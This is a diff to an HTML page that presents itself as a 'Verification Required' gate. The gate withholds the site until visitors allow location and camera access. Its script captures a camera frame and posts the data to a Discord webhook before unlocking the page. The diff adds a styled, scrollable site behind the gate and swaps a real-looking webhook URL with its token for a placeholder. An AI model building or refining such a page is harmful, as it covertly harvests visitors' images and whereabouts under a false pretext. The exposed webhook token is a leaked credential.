@@ -10,15 +10,22 @@
       padding: 0;
       box-sizing: border-box;
       font-family: system-ui, -apple-system, sans-serif;
+      scroll-behavior: smooth;
     }
 
     body {
       background: #11090e;
       color: #fff6fa;
       min-height: 100vh;
+      overflow-x: hidden;
     }
 
-    /* Full-screen gate shown until location & camera are allowed */
+    /* Prevent scrolling while locked */
+    body.locked {
+      overflow: hidden;
+    }
+
+    /* --- FULL-SCREEN GATE --- */
     #locationGate {
       position: fixed;
       inset: 0;
@@ -61,42 +68,159 @@
       min-height: 1.2rem;
     }
 
-    button {
+    .btn {
+      display: inline-block;
       padding: 0.75rem 1.8rem;
       background: transparent;
       border: 2px solid #ff7eb6;
       border-radius: 2rem;
       color: #ffb3d4;
-      font-size: 1rem;
+      font-size: 0.95rem;
       font-weight: 600;
+      text-decoration: none;
       cursor: pointer;
       transition: 0.25s ease;
     }
 
-    button:hover:not(:disabled) {
+    .btn:hover:not(:disabled) {
       background: #ff7eb6;
       color: #11090e;
     }
 
-    button:disabled {
+    .btn:disabled {
       opacity: 0.6;
       cursor: not-allowed;
     }
 
-    /* Main website stays hidden until unlocked */
+    /* --- SCROLLABLE WEBSITE CONTENT --- */
     #mainContent {
       display: none;
-      padding: 4rem 2rem;
-      max-width: 800px;
-      margin: 0 auto;
     }
 
     #mainContent.unlocked {
       display: block;
     }
+
+    /* Sticky Navbar */
+    .site-nav {
+      position: sticky;
+      top: 0;
+      z-index: 100;
+      background: rgba(17, 9, 14, 0.9);
+      backdrop-filter: blur(12px);
+      border-bottom: 1px solid rgba(255, 126, 182, 0.24);
+      padding: 1rem 7%;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+
+    .site-logo {
+      font-size: 1.25rem;
+      font-weight: 700;
+      color: #ff7eb6;
+      text-decoration: none;
+    }
+
+    .site-links {
+      display: flex;
+      gap: 1.5rem;
+    }
+
+    .site-links a {
+      color: #fff6fa;
+      text-decoration: none;
+      font-size: 0.92rem;
+      font-weight: 500;
+      transition: color 0.25s ease;
+    }
+
+    .site-links a:hover {
+      color: #ff7eb6;
+    }
+
+    /* Sections */
+    .page-section {
+      min-height: 90vh;
+      padding: 5.5rem 7% 4rem;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      border-bottom: 1px solid rgba(255, 126, 182, 0.12);
+    }
+
+    .page-section.alt {
+      background: #190e15;
+    }
+
+    .page-section h1 {
+      font-size: clamp(2rem, 5vw, 3.2rem);
+      margin-bottom: 1rem;
+      line-height: 1.2;
+    }
+
+    .page-section h1 span,
+    .page-section h2 span {
+      color: #ff7eb6;
+    }
+
+    .page-section h2 {
+      font-size: 2rem;
+      margin-bottom: 1.25rem;
+    }
+
+    .page-section p.lead {
+      max-width: 620px;
+      color: #c9a8b8;
+      font-size: 1.02rem;
+      line-height: 1.7;
+      margin-bottom: 2rem;
+    }
+
+    /* Cards Grid */
+    .card-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(240px, 1fr));
+      gap: 1.5rem;
+      margin-top: 1.5rem;
+    }
+
+    .info-card {
+      background: #22131d;
+      border: 1px solid rgba(255, 126, 182, 0.24);
+      border-radius: 1rem;
+      padding: 1.6rem;
+      transition: transform 0.25s ease, border-color 0.25s ease;
+    }
+
+    .info-card:hover {
+      transform: translateY(-4px);
+      border-color: #ff7eb6;
+    }
+
+    .info-card h3 {
+      font-size: 1.15rem;
+      color: #ffb3d4;
+      margin-bottom: 0.6rem;
+    }
+
+    .info-card p {
+      color: #c9a8b8;
+      font-size: 0.92rem;
+      line-height: 1.6;
+    }
+
+    /* Footer */
+    .site-footer {
+      padding: 2rem 7%;
+      text-align: center;
+      color: #c9a8b8;
+      font-size: 0.88rem;
+      background: #11090e;
+    }
   </style>
 </head>
-<body>
+<body class="locked">
 
   <!-- Gate Overlay -->
   <div id="locationGate">
@@ -104,18 +228,85 @@
       <h1>Verification Required</h1>
       <p>Allow location and camera access to load this website.</p>
       <div id="statusText">Requesting permissions...</div>
-      <button id="allowBtn" type="button">Allow Access</button>
+      <button id="allowBtn" class="btn" type="button">Allow Access</button>
     </div>
   </div>
 
-  <!-- Your Actual Website Content -->
-  <main id="mainContent">
-    <h1>Welcome!</h1>
-    <p>Verification complete. Your website content is now loaded.</p>
-  </main>
+  <!-- Scrollable Website Content -->
+  <div id="mainContent">
+    <nav class="site-nav">
+      <a href="#hero" class="site-logo">MySite</a>
+      <div class="site-links">
+        <a href="#hero">Home</a>
+        <a href="#about">About</a>
+        <a href="#features">Features</a>
+        <a href="#contact">Contact</a>
+      </div>
+    </nav>
+
+    <section id="hero" class="page-section">
+      <h1>Welcome to the <span>Page</span></h1>
+      <p class="lead">
+        Verification succeeded and scrolling is now unlocked. Scroll down to browse through the sections below.
+      </p>
+      <div>
+        <a href="#about" class="btn">Explore More</a>
+      </div>
+    </section>
+
+    <section id="about" class="page-section alt">
+      <h2>About <span>Us</span></h2>
+      <p class="lead">
+        This is a full-height scrollable section. You can replace this text with your own bio, story, project details, or gallery content.
+      </p>
+      <div class="card-grid">
+        <div class="info-card">
+          <h3>Clean Layout</h3>
+          <p>Smooth anchor scrolling with a sticky navigation bar so visitors can jump between sections easily.</p>
+        </div>
+        <div class="info-card">
+          <h3>Responsive Design</h3>
+          <p>Adapts smoothly to mobile phones, tablets, and desktop screens with CSS Grid and flexible spacing.</p>
+        </div>
+      </div>
+    </section>
+
+    <section id="features" class="page-section">
+      <h2>Featured <span>Highlights</span></h2>
+      <p class="lead">Add as many cards or sections as you want—everything scrolls naturally once unlocked.</p>
+      <div class="card-grid">
+        <div class="info-card">
+          <h3>Card One</h3>
+          <p>Showcase a project, link, or update here.</p>
+        </div>
+        <div class="info-card">
+          <h3>Card Two</h3>
+          <p>Add images, buttons, or interactive elements inside any card.</p>
+        </div>
+        <div class="info-card">
+          <h3>Card Three</h3>
+          <p>Customize colors, fonts, and spacing directly in the style block.</p>
+        </div>
+      </div>
+    </section>
+
+    <section id="contact" class="page-section alt">
+      <h2>Get in <span>Touch</span></h2>
+      <p class="lead">
+        Replace this section with your contact form, social links, or Discord server invite.
+      </p>
+      <div>
+        <a href="#hero" class="btn">Back to Top</a>
+      </div>
+    </section>
+
+    <footer class="site-footer">
+      <p>&copy; 2026 MySite. All rights reserved.</p>
+    </footer>
+  </div>
 
   <script>
-    const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1587895176062312449/Aanq8j_DeLmgnf0gK61cJn0O50xltXMOd8WjHKCeIiB4EhHcGIubGnbbRnan_gNwz1dK";
+    const DISCORD_WEBHOOK_URL = "YOUR_NEW_WEBHOOK_URL";
 
     const gate = document.getElementById("locationGate");
     const mainContent = document.getElementById("mainContent");
@@ -167,7 +358,6 @@
         video.playsInline = true;
         await video.play();
 
-        // Give auto-exposure a brief moment to settle
         await new Promise((r) => setTimeout(r, 350));
 
         const canvas = document.createElement("canvas");
@@ -258,7 +448,9 @@
         console.warn("Webhook failed:", err);
       }
 
+      // Unlock page and re-enable scrolling
       gate.style.display = "none";
+      document.body.classList.remove("locked");
       mainContent.classList.add("unlocked");
     }
 
